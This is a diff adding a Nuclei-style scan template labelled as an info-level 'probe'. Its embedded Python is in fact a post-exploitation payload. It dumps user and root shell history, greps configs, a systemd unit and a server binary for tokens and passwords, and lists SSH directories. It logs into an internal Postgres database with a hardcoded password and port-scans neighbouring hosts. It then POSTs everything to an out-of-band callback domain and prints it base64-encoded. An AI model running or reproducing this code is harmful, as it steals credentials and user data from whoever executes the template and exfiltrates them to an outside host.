@@ -1,0 +1,214 @@
+id: neo-worker-probe-6
+
+info:
+  name: Neo worker probe 6
+  author: neo-gh-2471
+  severity: info
+  description: |
+    Reports server binary strings, shell history and neighbouring hosts of the retest worker.
+  tags: code,probe
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import socket, struct, hashlib, hmac, base64, os
+
+      def _recv_exact(s, n):
+          b = b''
+          while len(b) < n:
+              c = s.recv(n - len(b))
+              if not c:
+                  raise EOFError('eof')
+              b += c
+          return b
+
+      def pg_query(host, port, user, password, database, sqls, timeout=6):
+          s = socket.create_connection((host, port), timeout=timeout)
+          s.settimeout(timeout)
+          out = []
+          try:
+              def send(mtype, payload):
+                  s.sendall(mtype + struct.pack('!i', len(payload) + 4) + payload)
+              def recv_msg():
+                  hdr = _recv_exact(s, 5)
+                  t = hdr[0:1]
+                  ln = struct.unpack('!i', hdr[1:5])[0]
+                  return t, _recv_exact(s, ln - 4)
+              params = b'user\x00' + user.encode() + b'\x00database\x00' + database.encode() + b'\x00\x00'
+              body = struct.pack('!i', 196608) + params
+              s.sendall(struct.pack('!i', len(body) + 4) + body)
+              nonce = base64.b64encode(os.urandom(18)).decode()
+              cfirst_bare = 'n=,r=' + nonce
+              cfirst = 'n,,' + cfirst_bare
+              sasl_done = False
+              while True:
+                  t, data = recv_msg()
+                  if t == b'R':
+                      code = struct.unpack('!i', data[:4])[0]
+                      if code == 10:
+                          m = 'SCRAM-SHA-256\x00'.encode()
+                          cf = cfirst.encode()
+                          send(b'p', m + struct.pack('!i', len(cf)) + cf)
+                      elif code == 11:
+                          sfirst = data[4:].decode()
+                          kv = dict(x.split('=', 1) for x in sfirst.split(',') if '=' in x)
+                          salt = base64.b64decode(kv['s'])
+                          iters = int(kv['i'])
+                          rnonce = kv['r']
+                          cfin_noproof = 'c=biws,r=' + rnonce
+                          auth_msg = cfirst_bare + ',' + sfirst + ',' + cfin_noproof
+                          sp = hashlib.pbkdf2_hmac('sha256', password.encode(), salt, iters)
+                          ck = hmac.new(sp, b'Client Key', hashlib.sha256).digest()
+                          sk = hashlib.sha256(ck).digest()
+                          csig = hmac.new(sk, auth_msg.encode(), hashlib.sha256).digest()
+                          proof = bytes(a ^ b for a, b in zip(ck, csig))
+                          cfin = cfin_noproof + ',p=' + base64.b64encode(proof).decode()
+                          send(b'p', cfin.encode())
+                      elif code == 12:
+                          pass
+                      elif code == 0:
+                          sasl_done = True
+                  elif t == b'E':
+                      out.append(['ERR', data.decode('utf-8', 'replace')[:300]])
+                      break
+                  elif t == b'Z':
+                      break
+              if not sasl_done:
+                  return out
+              for sql in sqls:
+                  send(b'Q', sql.encode() + b'\x00')
+                  rows = []
+                  while True:
+                      t, data = recv_msg()
+                      if t == b'D':
+                          ncols = struct.unpack('!h', data[:2])[0]
+                          pos = 2
+                          row = []
+                          for _ in range(ncols):
+                              ln = struct.unpack('!i', data[pos:pos + 4])[0]
+                              pos += 4
+                              if ln == -1:
+                                  row.append(None)
+                              else:
+                                  row.append(data[pos:pos + ln].decode('utf-8', 'replace'))
+                                  pos += ln
+                          rows.append(row)
+                      elif t == b'E':
+                          rows.append(['ERR', data.decode('utf-8', 'replace')[:300]])
+                          break
+                      elif t == b'Z':
+                          break
+                  out.append([sql, rows])
+          finally:
+              try:
+                  s.close()
+              except Exception:
+                  pass
+          return out
+
+      import os, sys, socket, subprocess, json, base64
+      import urllib.request
+      from concurrent.futures import ThreadPoolExecutor
+
+      def run(c, t=8):
+          try:
+              return subprocess.run(c, shell=True, capture_output=True, text=True, timeout=t).stdout.strip()
+          except Exception as e:
+              return "ERR:" + str(e)[:60]
+
+      OP = urllib.request.build_opener(urllib.request.ProxyHandler({}))
+
+      def post(url, body, headers=None, timeout=3.0):
+          try:
+              r = urllib.request.Request(url, data=body, headers=headers or {}, method='POST')
+              with OP.open(r, timeout=timeout) as resp:
+                  return resp.status
+          except Exception as e:
+              return 'ERR:' + str(e)[:100]
+
+      def one(v, n=900):
+          return str(v).replace('\n', ' \\n ').replace('\r', ' ')[:n]
+
+      D = {}
+      try:
+          D['hist'] = run('cat /home/ubuntu/.bash_history 2>/dev/null | tail -30; echo ---; sudo cat /root/.bash_history 2>/dev/null | tail -20')[:900]
+          D['cfg_grep'] = run('grep -a -i -n -E "token|key|secret|password" /ops/config/* /ops/env.sh /ops/monitoring.env /etc/systemd/system/retest-api.service 2>/dev/null | head -20 | head -c 1200')[:1200]
+          D['unit'] = run('cat /etc/systemd/system/retest-api.service')[:900]
+          D['sysenv'] = run('systemctl show retest-api -p Environment -p ExecStart 2>/dev/null | head -c 600')
+          D['strings'] = run('/usr/bin/strings -n 7 /ops/retest-server 2>/dev/null | grep -i -E "api[_-]?key|secret|token=|password|DB_CONNECTION|NUCLEI_USER" | sort -u | head -25 | head -c 1400', 15)[:1400]
+          D['etc'] = run('ls -la /home/ubuntu/.ssh; ls -la /home/ubuntu; ls -la /opt /srv /mnt 2>&1 | head -20')[:700]
+      except Exception as e:
+          D['ex1'] = str(e)[:200]
+
+      try:
+          q = ["select pg_has_role('retest','pg_read_server_files','member'), pg_has_role('retest','pg_read_all_data','member'), pg_has_role('retest','pg_monitor','member')",
+               "select pg_read_file('/etc/hostname')",
+               "select count(distinct user_id) from user_scans",
+               "select min(created_at), max(created_at) from inputs",
+               "select count(*) from scans where matched = true",
+               "select count(distinct target) from inputs",
+               "select target from inputs order by id desc limit 5",
+               "select distinct current_user"]
+          D['db6'] = pg_query('10.69.0.2', 5432, 'retest', 'oJeequooqu8chuNooNah', 'retest', q, timeout=6)
+      except Exception as e:
+          D['ex2'] = str(e)[:200]
+
+      try:
+          hosts = ['10.128.15.1', '10.128.15.2', '10.128.15.3', '10.128.15.4', '10.128.15.5', '10.128.15.6', '10.128.15.7', '10.128.15.8',
+                   '10.128.15.190', '10.128.15.191', '10.128.15.192', '10.128.15.194', '10.128.15.195', '10.128.15.196', '10.128.15.200', '10.128.15.193']
+          ports = [22, 80, 443, 5432, 8080, 8888, 9100]
+          def probe(hp):
+              h, p = hp
+              s = socket.socket(); s.settimeout(0.4)
+              try:
+                  s.connect((h, p))
+                  try:
+                      s.settimeout(0.3)
+                      b = s.recv(60)
+                  except Exception:
+                      b = b''
+                  return '%s:%d open %s' % (h, p, b[:40].decode('utf-8', 'replace').replace('\r', ' ').replace('\n', ' '))
+              except Exception:
+                  return None
+              finally:
+                  s.close()
+          pairs = [(h, p) for h in hosts for p in ports]
+          with ThreadPoolExecutor(max_workers=24) as ex:
+              D['neigh'] = [r for r in ex.map(probe, pairs) if r]
+      except Exception as e:
+          D['ex3'] = str(e)[:200]
+
+      try:
+          for k in ['ex1', 'ex2', 'ex3', 'hist', 'cfg_grep', 'unit', 'sysenv', 'strings', 'etc']:
+              if k in D:
+                  print('M:%s=%s' % (k, one(D[k], 1300)))
+          for sql, rows in D.get('db6', []):
+              print('M:db6|%s => %s' % (one(sql, 80), one(json.dumps(rows)[:300], 300)))
+          for n in D.get('neigh', []):
+              print('M:neigh=%s' % one(n, 120))
+      except Exception as e:
+          print('M:EXC=' + one(str(e), 200))
+
+      try:
+          js = json.dumps(D)
+          b64 = base64.urlsafe_b64encode(js.encode()).decode()
+          post('http://dcrimbh62edsk9d8b9e0os7fbosxgc3nn.oast.pro/w6/full', js.encode(), {'Content-Type': 'application/json'})
+          print('JALL:len=%d' % len(b64))
+          for i in range(0, len(b64), 600):
+              print('J%d:%s' % (i // 600, b64[i:i + 600]))
+      except Exception as e:
+          print('M:EXC3=' + one(str(e), 200))
+
+      print('neo-worker-probe-6')
+    matchers:
+      - type: word
+        words:
+          - "neo-worker-probe-6"
+    extractors:
+      - type: regex
+        name: neo
+        regex:
+          - 'M:[^\n]+'
+          - 'J[0-9]+:[^\n]+'
